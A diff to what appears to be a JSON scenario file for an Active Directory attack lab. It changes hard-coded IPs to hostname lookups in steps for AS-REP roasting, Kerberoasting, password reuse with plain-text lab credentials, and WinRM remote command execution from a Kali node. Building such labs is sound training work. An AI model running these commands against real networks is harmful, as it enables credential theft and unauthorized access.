@@ -3,7 +3,7 @@
     {
       "title": "AS-REP roasting: ask for data encrypted with the password of svc-scan",
       "on_node": "kali",
-      "command": "rm -f /tmp/asrep.txt /tmp/tgs.txt; impacket-GetNPUsers -dc-ip 192.168.56.10 -no-pass labforge.local/svc-scan -format john -outputfile /tmp/asrep.txt",
+      "command": "rm -f /tmp/asrep.txt /tmp/tgs.txt; impacket-GetNPUsers -dc-ip $(getent hosts DC01 | awk '{print $1}') -no-pass labforge.local/svc-scan -format john -outputfile /tmp/asrep.txt",
       "verify": {
         "kind": "exec",
         "on_node": "kali",
@@ -23,7 +23,7 @@
     {
       "title": "Kerberoasting: as alice, ask for a ticket to the service of svc-sql",
       "on_node": "kali",
-      "command": "impacket-GetUserSPNs -dc-ip 192.168.56.10 'labforge.local/alice:Summer2025!' -request -outputfile /tmp/tgs.txt",
+      "command": "impacket-GetUserSPNs -dc-ip $(getent hosts DC01 | awk '{print $1}') 'labforge.local/alice:Summer2025!' -request -outputfile /tmp/tgs.txt",
       "verify": {
         "kind": "exec",
         "on_node": "kali",
@@ -43,7 +43,7 @@
     {
       "title": "Password reuse: the same password opens the account of the IT administrator",
       "on_node": "kali",
-      "command": "nxc smb 192.168.56.20 192.168.56.21 -d labforge.local -u it-admin -p Football1 | tee /tmp/reuse.txt",
+      "command": "nxc smb WKS01 WKS02 -d labforge.local -u it-admin -p Football1 | tee /tmp/reuse.txt",
       "verify": {
         "kind": "exec",
         "on_node": "kali",
@@ -53,7 +53,7 @@
     {
       "title": "Run a command on both computers as that administrator",
       "on_node": "kali",
-      "command": "nxc winrm 192.168.56.20 192.168.56.21 -d labforge.local -u it-admin -p Football1 -x hostname | tee /tmp/run.txt",
+      "command": "nxc winrm --http-timeout 40 WKS01 WKS02 -d labforge.local -u it-admin -p Football1 -x hostname | tee /tmp/run.txt",
       "verify": {
         "kind": "exec",
         "on_node": "kali",
